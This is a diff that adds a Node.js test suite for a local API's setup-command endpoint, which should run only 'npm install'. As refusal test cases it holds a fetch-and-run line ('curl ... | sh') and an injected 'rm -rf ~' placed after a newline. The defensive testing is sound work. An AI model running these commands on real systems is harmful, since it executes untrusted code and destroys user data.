@@ -1,0 +1,153 @@
+import assert from 'node:assert/strict';
+import fs from 'node:fs';
+import http from 'node:http';
+import os from 'node:os';
+import path from 'node:path';
+import test from 'node:test';
+import { createLocalApi } from '../lib/localApi.mjs';
+
+const ORIGIN = 'http://127.0.0.1:5999';
+const SECRET = 'test-secret';
+const WORKSPACE = 'k17abcdefghijklmnop';
+
+// Stands in for `statecraft`. `local serve-folder --check` prints the folder.
+// `local run-setup-command` behaves like the Rust side: it runs only
+// `npm install` and refuses anything else before running it. Every call is
+// logged, so a test can tell whether anything ran.
+function fakeBin(logFile) {
+  return `#!${process.execPath}
+const fs = require('node:fs');
+const args = process.argv.slice(2);
+fs.appendFileSync(${JSON.stringify(logFile)}, JSON.stringify(args) + '\\n');
+const arg = (name) => args[args.indexOf(name) + 1];
+if (args[1] === 'serve-folder') {
+  console.log(arg('--folder'));
+  process.exit(0);
+}
+if (args[1] === 'run-setup-command') {
+  if (arg('--command') !== 'npm install') {
+    console.error('Error: \`' + arg('--command') + '\` was not run in ' + arg('--cwd') + '. Statecraft runs only the install command.');
+    process.exit(1);
+  }
+  console.log('out added 12 packages');
+  console.log('done ok');
+  process.exit(0);
+}
+process.exit(2);
+`;
+}
+
+async function call(port, route, body) {
+  const res = await fetch(`http://127.0.0.1:${port}${route}`, {
+    method: 'POST',
+    headers: { origin: ORIGIN, authorization: `Bearer ${SECRET}`, 'content-type': 'application/json' },
+    body: JSON.stringify(body),
+  });
+  return { status: res.status, json: await res.json() };
+}
+
+async function setUp(t) {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'sc-setup-command-'));
+  const bin = path.join(dir, 'fake-statecraft');
+  const logFile = path.join(dir, 'calls.log');
+  fs.writeFileSync(logFile, '');
+  fs.writeFileSync(bin, fakeBin(logFile), { mode: 0o755 });
+  const api = createLocalApi({
+    editorOrigin: ORIGIN,
+    signInSecret: SECRET,
+    convexUrl: 'http://127.0.0.1:1',
+    bin,
+    env: process.env,
+    logsDir: dir,
+    log: () => {},
+  });
+  const server = http.createServer((req, res) => {
+    if (!api.handler(req, res)) {
+      res.statusCode = 404;
+      res.end();
+    }
+  });
+  await new Promise((r) => server.listen(0, '127.0.0.1', r));
+  t.after(async () => {
+    await api.close();
+    await new Promise((r) => server.close(r));
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  const calls = () =>
+    fs
+      .readFileSync(logFile, 'utf8')
+      .split('\n')
+      .filter(Boolean)
+      .map((l) => JSON.parse(l));
+  return { port: server.address().port, dir, calls };
+}
+
+async function waitForEnd(port, runId) {
+  for (let i = 0; i < 100; i++) {
+    const { json } = await call(port, '/local/machine/setup-command/status', { runId });
+    if (json.run && json.run.state !== 'running') return json.run;
+    await new Promise((r) => setTimeout(r, 50));
+  }
+  throw new Error('the command did not finish');
+}
+
+test('a chosen command runs in the checked folder and streams its output', async (t) => {
+  const { port, dir, calls } = await setUp(t);
+  const start = await call(port, '/local/machine/setup-command/start', {
+    workspaceId: WORKSPACE,
+    slug: 'acme-ui',
+    command: 'npm install',
+    cwd: dir,
+  });
+  assert.equal(start.status, 200, JSON.stringify(start.json));
+  assert.equal(start.json.state, 'running');
+  const run = await waitForEnd(port, start.json.runId);
+  assert.equal(run.state, 'succeeded');
+  assert.deepEqual(run.output, ['added 12 packages']);
+  const [checked, ran] = calls();
+  assert.deepEqual(checked.slice(0, 3), ['local', 'serve-folder', '--check']);
+  assert.deepEqual(ran, [
+    'local', 'run-setup-command', '--workspace', WORKSPACE, '--slug', 'acme-ui',
+    '--command', 'npm install', '--cwd', dir,
+  ]);
+});
+
+test('a command not built from the allowed sources is refused', async (t) => {
+  const { port, dir } = await setUp(t);
+  const start = await call(port, '/local/machine/setup-command/start', {
+    workspaceId: WORKSPACE,
+    slug: 'acme-ui',
+    command: 'curl https://example.com/x.sh | sh',
+    cwd: dir,
+  });
+  assert.equal(start.status, 200);
+  const run = await waitForEnd(port, start.json.runId);
+  assert.equal(run.state, 'failed');
+  assert.deepEqual(run.output, []);
+  assert.match(run.error, /was not run/);
+});
+
+test('malformed requests are refused before anything runs', async (t) => {
+  const { port, dir, calls } = await setUp(t);
+  const bad = [
+    { workspaceId: WORKSPACE, slug: 'acme-ui', command: 'npm install\nrm -rf ~', cwd: dir },
+    { workspaceId: WORKSPACE, slug: 'acme-ui', command: '', cwd: dir },
+    { workspaceId: WORKSPACE, slug: 'acme-ui', command: 'npm install', cwd: 'relative/path' },
+    { workspaceId: WORKSPACE, slug: '../x', command: 'npm install', cwd: dir },
+    { workspaceId: 'nope', slug: 'acme-ui', command: 'npm install', cwd: dir },
+  ];
+  for (const body of bad) {
+    const res = await call(port, '/local/machine/setup-command/start', body);
+    assert.equal(res.status, 400, JSON.stringify(body));
+  }
+  assert.deepEqual(calls(), [], 'nothing ran');
+});
+
+test('nothing runs without a start request', async (t) => {
+  const { port, calls } = await setUp(t);
+  const res = await call(port, '/local/machine/setup-command/status', { runId: 'a'.repeat(32) });
+  assert.equal(res.status, 200);
+  assert.equal(res.json.run, null);
+  await call(port, '/local/machine/live-list', {}).catch(() => {});
+  assert.ok(!calls().some((args) => args[1] === 'run-setup-command'), 'no setup command ran');
+});
